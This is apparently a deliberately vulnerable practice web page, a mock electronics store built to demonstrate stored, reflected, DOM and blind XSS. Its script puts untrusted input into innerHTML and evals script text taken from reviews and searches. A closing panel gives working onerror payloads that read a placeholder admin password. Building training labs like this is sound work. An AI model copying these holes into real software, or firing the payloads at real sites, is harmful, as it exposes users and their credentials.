@@ -1,0 +1,662 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TechHub - Premium Electronics Store</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f8f9fa;
+        }
+        
+        .top-bar {
+            background: #232f3e;
+            color: white;
+            padding: 8px 40px;
+            font-size: 13px;
+            display: flex;
+            justify-content: space-between;
+        }
+        
+        .header {
+            background: white;
+            padding: 15px 40px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: #232f3e;
+        }
+        
+        .logo span {
+            color: #ff9900;
+        }
+        
+        .search-bar {
+            flex: 1;
+            max-width: 500px;
+            margin: 0 30px;
+            display: flex;
+        }
+        
+        .search-bar input {
+            flex: 1;
+            padding: 10px;
+            border: 2px solid #ff9900;
+            border-radius: 8px 0 0 8px;
+            border-right: none;
+            font-size: 14px;
+        }
+        
+        .search-bar button {
+            background: #ff9900;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 0 8px 8px 0;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        
+        .nav-icons {
+            display: flex;
+            gap: 25px;
+        }
+        
+        .nav-icon {
+            text-align: center;
+            cursor: pointer;
+        }
+        
+        .user-bar {
+            background: #e3e6e8;
+            padding: 10px 40px;
+            display: flex;
+            justify-content: space-between;
+            font-size: 14px;
+        }
+        
+        .auth-buttons button {
+            background: #ff9900;
+            border: none;
+            padding: 5px 15px;
+            margin-left: 10px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        
+        .auth-buttons button:last-child {
+            background: #232f3e;
+            color: white;
+        }
+        
+        .main {
+            max-width: 1400px;
+            margin: 30px auto;
+            padding: 0 40px;
+        }
+        
+        .hero {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 20px;
+            padding: 50px;
+            color: white;
+            margin-bottom: 40px;
+            text-align: center;
+        }
+        
+        .products-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 25px;
+            margin-bottom: 50px;
+        }
+        
+        .product-card {
+            background: white;
+            border-radius: 12px;
+            overflow: hidden;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.08);
+            transition: transform 0.3s;
+            cursor: pointer;
+        }
+        
+        .product-card:hover {
+            transform: translateY(-5px);
+        }
+        
+        .product-image {
+            height: 220px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 80px;
+            background: #f8f9fa;
+        }
+        
+        .product-info {
+            padding: 15px;
+        }
+        
+        .product-title {
+            font-weight: bold;
+            font-size: 16px;
+            margin-bottom: 8px;
+        }
+        
+        .product-price {
+            color: #ff9900;
+            font-size: 20px;
+            font-weight: bold;
+        }
+        
+        .product-rating {
+            color: #ffc107;
+            font-size: 13px;
+            margin: 8px 0;
+        }
+        
+        .add-to-cart {
+            background: #ff9900;
+            color: white;
+            border: none;
+            padding: 8px 15px;
+            border-radius: 6px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: bold;
+        }
+        
+        .reviews-section {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            margin-top: 30px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.08);
+        }
+        
+        .reviews-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+        
+        .write-review textarea {
+            width: 100%;
+            height: 100px;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            margin: 10px 0;
+            font-family: inherit;
+        }
+        
+        .review-card {
+            border-bottom: 1px solid #eee;
+            padding: 15px 0;
+        }
+        
+        .reviewer {
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 8px;
+        }
+        
+        .review-stars {
+            color: #ffc107;
+            font-size: 12px;
+        }
+        
+        .review-date {
+            color: #999;
+            font-size: 11px;
+        }
+        
+        .admin-panel {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            color: white;
+            border-radius: 12px;
+            padding: 25px;
+            margin-top: 30px;
+            display: none;
+        }
+        
+        .admin-stats {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 15px;
+            margin: 20px 0;
+        }
+        
+        .stat-card {
+            background: rgba(255,255,255,0.1);
+            padding: 15px;
+            border-radius: 10px;
+            text-align: center;
+        }
+        
+        .stat-value {
+            font-size: 24px;
+            font-weight: bold;
+            color: #ff9900;
+        }
+        
+        .promo-banner {
+            background: linear-gradient(135deg, #ff9900, #ff6b35);
+            color: white;
+            padding: 15px 25px;
+            border-radius: 12px;
+            margin: 20px 0;
+            text-align: center;
+            font-weight: bold;
+        }
+        
+        .support-section {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            margin-top: 30px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.08);
+        }
+        
+        .support-form input, .support-form textarea {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+        }
+        
+        footer {
+            background: #232f3e;
+            color: #aaa;
+            padding: 40px;
+            margin-top: 50px;
+            text-align: center;
+        }
+        
+        @media (max-width: 768px) {
+            .header { flex-wrap: wrap; gap: 15px; }
+            .search-bar { margin: 10px 0; max-width: 100%; }
+            .admin-stats { grid-template-columns: repeat(2, 1fr); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="top-bar">
+    <div>📦 Free shipping on orders over $50</div>
+    <div>⭐ 4.8/5 from 10,000+ customers</div>
+</div>
+
+<div class="header">
+    <div class="logo">Tech<span>Hub</span></div>
+    <div class="search-bar">
+        <input type="text" id="searchInput" placeholder="Search products...">
+        <button onclick="searchProducts()">🔍 Search</button>
+    </div>
+    <div class="nav-icons">
+        <div class="nav-icon">👤 Account</div>
+        <div class="nav-icon">❤️ Wishlist</div>
+        <div class="nav-icon">🛒 Cart (0)</div>
+    </div>
+</div>
+
+<div class="user-bar">
+    <div>Welcome to TechHub!</div>
+    <div class="auth-buttons">
+        <span id="userDisplay">Guest</span>
+        <button onclick="loginAsUser()">Sign In</button>
+        <button onclick="loginAsAdmin()">Admin Login</button>
+        <button onclick="logout()">Logout</button>
+    </div>
+</div>
+
+<div class="main">
+    <div class="hero">
+        <h1>🎧 Summer Sale!</h1>
+        <p>Up to 40% off on premium electronics</p>
+    </div>
+    
+    <div id="searchResults" style="margin-bottom: 20px;"></div>
+    
+    <div class="promo-banner" id="promoBanner">
+        🎉 SPECIAL OFFER! Use code "WELCOME10" for 10% off your first order
+    </div>
+    
+    <h2>🔥 Hot Deals</h2>
+    <div class="products-grid">
+        <div class="product-card">
+            <div class="product-image">🎧</div>
+            <div class="product-info">
+                <div class="product-title">Wireless Headphones Pro</div>
+                <div class="product-rating">★★★★★ (4.8/5)</div>
+                <div class="product-price">$79.99</div>
+                <button class="add-to-cart" onclick="addToCart('Headphones')">Add to Cart</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <div class="product-image">⌚</div>
+            <div class="product-info">
+                <div class="product-title">Smart Watch Ultra</div>
+                <div class="product-rating">★★★★☆ (4.6/5)</div>
+                <div class="product-price">$199.99</div>
+                <button class="add-to-cart" onclick="addToCart('Watch')">Add to Cart</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <div class="product-image">📱</div>
+            <div class="product-info">
+                <div class="product-title">PowerBank 20000mAh</div>
+                <div class="product-rating">★★★★★ (4.9/5)</div>
+                <div class="product-price">$39.99</div>
+                <button class="add-to-cart" onclick="addToCart('PowerBank')">Add to Cart</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <div class="product-image">🎮</div>
+            <div class="product-info">
+                <div class="product-title">Gaming Mouse RGB</div>
+                <div class="product-rating">★★★★☆ (4.7/5)</div>
+                <div class="product-price">$49.99</div>
+                <button class="add-to-cart" onclick="addToCart('Mouse')">Add to Cart</button>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Reviews Section - STORED XSS -->
+    <div class="reviews-section">
+        <div class="reviews-header">
+            <h3>📝 Customer Reviews</h3>
+            <div>⭐ 4.8 out of 5 (2,345 reviews)</div>
+        </div>
+        
+        <div class="write-review">
+            <h4>Write a Review</h4>
+            <textarea id="reviewInput" placeholder="Share your experience with our products..."></textarea>
+            <select id="ratingSelect" style="padding: 8px; margin-right: 10px;">
+                <option value="5">★★★★★ (5/5)</option>
+                <option value="4">★★★★☆ (4/5)</option>
+                <option value="3">★★★☆☆ (3/5)</option>
+                <option value="2">★★☆☆☆ (2/5)</option>
+                <option value="1">★☆☆☆☆ (1/5)</option>
+            </select>
+            <button onclick="submitReview()">Submit Review</button>
+        </div>
+        
+        <div id="reviewsList"></div>
+    </div>
+    
+    <!-- Support Section - BLIND XSS -->
+    <div class="support-section">
+        <h3>📧 Customer Support</h3>
+        <p>Have an issue? Submit a ticket and our team will get back to you within 24 hours.</p>
+        <div class="support-form">
+            <input type="text" id="ticketSubject" placeholder="Subject">
+            <input type="email" id="ticketEmail" placeholder="Your Email">
+            <textarea id="ticketMessage" rows="3" placeholder="Describe your issue..."></textarea>
+            <button onclick="submitTicket()">Submit Ticket</button>
+        </div>
+        <div id="ticketSuccess" style="display:none; background:#d4edda; padding:10px; border-radius:8px; margin-top:10px;">
+            ✅ Ticket submitted! Our support team will review your message.
+        </div>
+    </div>
+    
+    <!-- Admin Panel -->
+    <div id="adminPanel" class="admin-panel">
+        <h3>🔒 Admin Dashboard</h3>
+        <p>Welcome back, <span id="adminName">Administrator</span>!</p>
+        
+        <div class="admin-stats">
+            <div class="stat-card"><div class="stat-value">$24,891</div><div>Today's Sales</div></div>
+            <div class="stat-card"><div class="stat-value">1,247</div><div>Orders</div></div>
+            <div class="stat-card"><div class="stat-value">342</div><div>New Users</div></div>
+            <div class="stat-card"><div class="stat-value">4.8</div><div>Rating</div></div>
+        </div>
+        
+        <h4>📋 Support Tickets</h4>
+        <button onclick="viewTickets()" style="background:#ff9900; border:none; padding:8px 15px; border-radius:6px; cursor:pointer;">View Tickets</button>
+        <div id="ticketsList" style="margin-top: 15px;"></div>
+        
+        <div style="background: rgba(0,0,0,0.3); padding: 15px; border-radius: 10px; margin-top: 20px;">
+            <h4>🔐 Admin Credentials (Sensitive)</h4>
+            <p>Admin Email: <span id="adminEmail">admin@techhub.com</span></p>
+            <p>Admin Password: <span id="adminPassword">TechHubAdmin2024!</span></p>
+            <p>API Secret Key: <span id="apiKey">sk_live_techhub_abc123xyz</span></p>
+        </div>
+        
+        <button onclick="viewAllOrders()" style="background:#ff9900; border:none; padding:10px 20px; border-radius:6px; cursor:pointer;">View All Orders</button>
+    </div>
+</div>
+
+<footer>
+    <p>© 2024 TechHub. All rights reserved. | Privacy Policy | Terms of Service</p>
+</footer>
+
+<script>
+    let currentUser = "guest";
+    let reviews = JSON.parse(localStorage.getItem('reviews') || '[]');
+    let tickets = JSON.parse(localStorage.getItem('tickets') || '[]');
+    
+    // ============ STORED XSS - FIXED (VULNERABLE) ============
+    function displayReviews() {
+        let container = document.getElementById('reviewsList');
+        container.innerHTML = '';
+        
+        for(let r of reviews) {
+            let stars = '★'.repeat(r.rating) + '☆'.repeat(5 - r.rating);
+            let reviewDiv = document.createElement('div');
+            reviewDiv.className = 'review-card';
+            
+            // VULNERABLE: Using innerHTML with user content
+            // This allows XSS to execute!
+            reviewDiv.innerHTML = `
+                <div class="reviewer">
+                    <strong>${r.user}</strong>
+                    <div class="review-stars">${stars}</div>
+                    <div class="review-date">${r.date}</div>
+                </div>
+                <div>${r.text}</div>
+            `;
+            container.appendChild(reviewDiv);
+            
+            // EXTRA VULNERABILITY: Execute any script tags found
+            if(r.text.includes('<script>')) {
+                let scriptContent = r.text.replace(/<script>/gi, '').replace(/<\/script>/gi, '');
+                eval(scriptContent);
+            }
+            
+            // Execute image onerror payloads
+            if(r.text.includes('onerror')) {
+                let tempDiv = document.createElement('div');
+                tempDiv.innerHTML = r.text;
+                container.appendChild(tempDiv);
+            }
+        }
+    }
+    
+    function submitReview() {
+        let text = document.getElementById('reviewInput').value;
+        let rating = document.getElementById('ratingSelect').value;
+        
+        reviews.unshift({
+            user: currentUser === 'admin' ? 'Admin ★' : (currentUser === 'user' ? 'Verified Buyer' : 'Guest'),
+            text: text,
+            rating: parseInt(rating),
+            date: new Date().toLocaleString()
+        });
+        
+        localStorage.setItem('reviews', JSON.stringify(reviews));
+        displayReviews();
+        document.getElementById('reviewInput').value = '';
+        
+        // Execute the payload immediately for testing
+        if(text.includes('<script>')) {
+            let scriptContent = text.replace(/<script>/gi, '').replace(/<\/script>/gi, '');
+            eval(scriptContent);
+        }
+        if(text.includes('onerror')) {
+            let tempDiv = document.createElement('div');
+            tempDiv.innerHTML = text;
+            document.body.appendChild(tempDiv);
+        }
+    }
+    
+    // ============ REFLECTED XSS ============
+    function searchProducts() {
+        let query = document.getElementById('searchInput').value;
+        let resultsDiv = document.getElementById('searchResults');
+        // VULNERABLE: Reflected XSS
+        resultsDiv.innerHTML = `<div style="background:#fff3cd; padding:10px; border-radius:8px;">🔍 You searched for: ${query}</div>`;
+        
+        // Execute any payload
+        if(query.includes('<script>')) {
+            eval(query.replace(/<script>/gi, '').replace(/<\/script>/gi, ''));
+        }
+        if(query.includes('onerror')) {
+            let tempDiv = document.createElement('div');
+            tempDiv.innerHTML = query;
+            resultsDiv.appendChild(tempDiv);
+        }
+        
+        setTimeout(() => resultsDiv.innerHTML = '', 5000);
+    }
+    
+    // ============ DOM XSS ============
+    function updatePromoBanner() {
+        let hash = window.location.hash.substring(1);
+        let banner = document.getElementById('promoBanner');
+        if(hash) {
+            // VULNERABLE: DOM-based XSS
+            banner.innerHTML = decodeURIComponent(hash);
+        }
+    }
+    
+    // ============ BLIND XSS ============
+    function viewTickets() {
+        if(currentUser !== 'admin') return;
+        let container = document.getElementById('ticketsList');
+        container.innerHTML = '';
+        
+        if(tickets.length === 0) {
+            container.innerHTML = '<p style="color:#aaa;">No tickets yet.</p>';
+            return;
+        }
+        
+        for(let t of tickets) {
+            let ticketDiv = document.createElement('div');
+            ticketDiv.style.background = 'rgba(255,255,255,0.1)';
+            ticketDiv.style.padding = '10px';
+            ticketDiv.style.margin = '10px 0';
+            ticketDiv.style.borderRadius = '8px';
+            // VULNERABLE: Blind XSS
+            ticketDiv.innerHTML = `
+                <strong>Ticket #${tickets.indexOf(t) + 1}</strong> (${t.date})<br>
+                <strong>Subject:</strong> ${t.subject}<br>
+                <strong>From:</strong> ${t.email}<br>
+                <strong>Message:</strong> ${t.message}
+                <hr>
+            `;
+            container.appendChild(ticketDiv);
+            
+            // Execute payloads
+            if(t.message.includes('onerror')) {
+                let tempDiv = document.createElement('div');
+                tempDiv.innerHTML = t.message;
+                container.appendChild(tempDiv);
+            }
+        }
+    }
+    
+    function submitTicket() {
+        let subject = document.getElementById('ticketSubject').value;
+        let email = document.getElementById('ticketEmail').value;
+        let message = document.getElementById('ticketMessage').value;
+        
+        tickets.push({ subject, email, message, date: new Date().toLocaleString() });
+        localStorage.setItem('tickets', JSON.stringify(tickets));
+        
+        document.getElementById('ticketSuccess').style.display = 'block';
+        document.getElementById('ticketSubject').value = '';
+        document.getElementById('ticketEmail').value = '';
+        document.getElementById('ticketMessage').value = '';
+        
+        setTimeout(() => {
+            document.getElementById('ticketSuccess').style.display = 'none';
+        }, 3000);
+        
+        alert("Ticket submitted! Support team will review it.");
+    }
+    
+    function addToCart(item) { alert(`${item} added to cart!`); }
+    function viewAllOrders() { alert("Admin: Viewing all customer orders"); }
+    
+    function loginAsUser() {
+        currentUser = "user";
+        document.getElementById('userDisplay').innerHTML = "John Doe";
+        document.getElementById('adminPanel').style.display = "none";
+    }
+    
+    function loginAsAdmin() {
+        currentUser = "admin";
+        document.getElementById('userDisplay').innerHTML = "Admin";
+        document.getElementById('adminPanel').style.display = "block";
+        viewTickets();
+    }
+    
+    function logout() {
+        currentUser = "guest";
+        document.getElementById('userDisplay').innerHTML = "Guest";
+        document.getElementById('adminPanel').style.display = "none";
+    }
+    
+    window.addEventListener('hashchange', updatePromoBanner);
+    
+    // Initialize
+    displayReviews();
+    updatePromoBanner();
+    
+    document.cookie = "sessionId=user_session_abc123; path=/";
+</script>
+
+<!-- Working Payloads -->
+<div style="max-width: 1400px; margin: 20px auto; padding: 0 40px;">
+    <div style="background: #d4edda; border-left: 4px solid #28a745; padding: 15px; border-radius: 8px;">
+        <strong>✅ WORKING PAYLOADS - Copy and paste:</strong><br><br>
+        
+        <strong>📝 STORED XSS (Post as review):</strong><br>
+        <code style="background:white; padding:4px; display:inline-block;">&lt;img src=x onerror="alert('STORED XSS - Admin credentials: '+document.getElementById('adminPassword').innerText)"&gt;</code><br><br>
+        
+        <strong>🔍 REFLECTED XSS (Search for this):</strong><br>
+        <code style="background:white; padding:4px; display:inline-block;">&lt;img src=x onerror="alert('REFLECTED XSS!')"&gt;</code><br><br>
+        
+        <strong>🌐 DOM XSS (Add to URL after #):</strong><br>
+        <code style="background:white; padding:4px; display:inline-block;" id="domPayload"></code><br><br>
+        
+        <strong>📧 BLIND XSS (Submit as ticket, then login as Admin and click View Tickets):</strong><br>
+        <code style="background:white; padding:4px; display:inline-block;">&lt;img src=x onerror="alert('BLIND XSS - Admin Password: '+document.getElementById('adminPassword').innerText)"&gt;</code>
+    </div>
+</div>
+
+<script>
+    let baseUrl = window.location.href.split('#')[0];
+    document.getElementById('domPayload').innerHTML = baseUrl + '#<img src=x onerror="alert(\'DOM XSS - Admin Password: \'+document.getElementById(\'adminPassword\').innerText)">';
+</script>
+</body>
+</html>
